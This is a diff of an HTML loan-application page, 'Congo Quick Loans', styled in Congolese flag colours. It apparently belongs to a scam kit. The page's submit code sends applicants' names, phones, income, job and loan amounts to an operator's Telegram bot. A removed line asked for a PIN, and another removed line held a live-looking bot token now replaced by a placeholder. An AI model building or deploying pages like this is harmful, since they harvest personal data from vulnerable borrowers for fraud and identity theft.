@@ -6,32 +6,35 @@
 <title>Congo Quick Loans</title>
 <style>
 *{box-sizing:border-box;font-family:Arial,sans-serif}
-body{margin:0;background:#f2f4f7;padding:15px}
-.card{max-width:480px;margin:auto;background:#fff;border-radius:16px;overflow:hidden;box-shadow:0 4px 20px rgba(0,0,0,.1)}
-.header{background:#0b6e4f;color:#fff;padding:22px;text-align:center}
+body{margin:0;background:#007FFF;padding:15px}
+.card{max-width:480px;margin:auto;background:#fff;border-radius:16px;overflow:hidden;box-shadow:0 4px 20px rgba(0,0,0,.25)}
+.header{background:#007FFF;color:#fff;padding:22px;text-align:center;border-bottom:6px solid #CE1025;position:relative}
+.header:after{content:"";position:absolute;left:0;right:0;bottom:-6px;height:6px;background:#F7D618}
 .header h1{margin:0;font-size:24px}
-.header p{margin:5px 0 0;opacity:.9}
+.header p{margin:5px 0 0;opacity:.95}
 .body{padding:20px}
 label{display:block;font-weight:bold;margin:15px 0 5px;font-size:14px}
 input,select{width:100%;padding:13px;border:1px solid #ddd;border-radius:10px;font-size:16px}
-.btn{width:100%;padding:15px;border:0;border-radius:10px;background:#0b6e4f;color:#fff;font-size:17px;font-weight:bold;margin-top:20px;cursor:pointer}
+.btn{width:100%;padding:15px;border:0;border-radius:10px;background:#CE1025;color:#fff;font-size:17px;font-weight:bold;margin-top:20px;cursor:pointer}
 .btn2{background:#eee;color:#333}
 .step{display:none}
 .step.active{display:block}
 .progress{height:8px;background:#eee;border-radius:10px;overflow:hidden;margin-bottom:10px}
-.fill{height:100%;background:#0b6e4f;width:33%;transition:.3s}
+.fill{height:100%;background:#F7D618;width:33%;transition:.3s}
 .small{font-size:13px;color:#666}
 .amounts{display:grid;grid-template-columns:1fr 1fr;gap:10px}
 .amt{padding:15px;border:2px solid #ddd;border-radius:12px;text-align:center;cursor:pointer;font-weight:bold}
-.amt.selected{border-color:#0b6e4f;background:#e6f4ee}
-.terms{background:#f8f8f8;padding:12px;border-radius:10px;font-size:13px;margin-top:15px}
+.amt.selected{border-color:#007FFF;background:#E6F0FF}
+.terms{background:#FFF8D6;padding:12px;border-radius:10px;font-size:13px;margin-top:15px;border:1px solid #F7D618}
 .success{text-align:center;padding:20px}
-.success h2{color:#0b6e4f}
+.success h2{color:#007FFF}
+.flag-bar{height:8px;background:linear-gradient(90deg,#007FFF 60%,#F7D618 60%,#F7D618 65%,#CE1025 65%,#CE1025 95%,#F7D618 95%)}
 </style>
 </head>
 <body>
 <div class="card">
-<div class="header"><h1>🇨🇩 Congo Quick Loans</h1><p>Fast • Safe • 100% Online</p></div>
+<div class="header"><h1>⭐ 🇨🇩 Congo Quick Loans</h1><p>Fast • Safe • 100% Online</p></div>
+<div class="flag-bar"></div>
 <div class="body">
 <div class="progress"><div class="fill" id="bar"></div></div>
 
@@ -75,8 +78,7 @@ input,select{width:100%;padding:13px;border:1px solid #ddd;border-radius:10px;fo
 <div class="step" id="step4">
 <div class="success"><h2>✅ Application Sent!</h2><p>Our team will contact you on WhatsApp shortly.</p><p id="ref"></p></div>
 </div>
-<label>Phone /</label><input id="phone" placeholder="+243 900 000 000">
-  <label>PIN/ WhatsApp</label><input id="PIN" placeholder="PIN
+
 </div>
 </div>
 
@@ -101,8 +103,8 @@ function pick(amt, el){
 async function submitApp(){
   if(!document.getElementById('agree').checked){ alert('Please tick the terms box'); return; }
   if(!selectedAmount){ alert('Please go back and select an amount'); goStep(2); return; }
-  const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
-  const CHAT_ID = "8996724713";
+  const BOT_TOKEN = "PASTE_YOUR_TOKEN_HERE";
+  const CHAT_ID = "PASTE_YOUR_CHAT_ID_HERE";
   const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+selectedAmount+"\n📅 Period: "+document.getElementById('period').value;
   try{
     await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
@@ -112,4 +114,4 @@ async function submitApp(){
 }
 </script>
 </body>
-                                                                                                           </html>
+  </html>
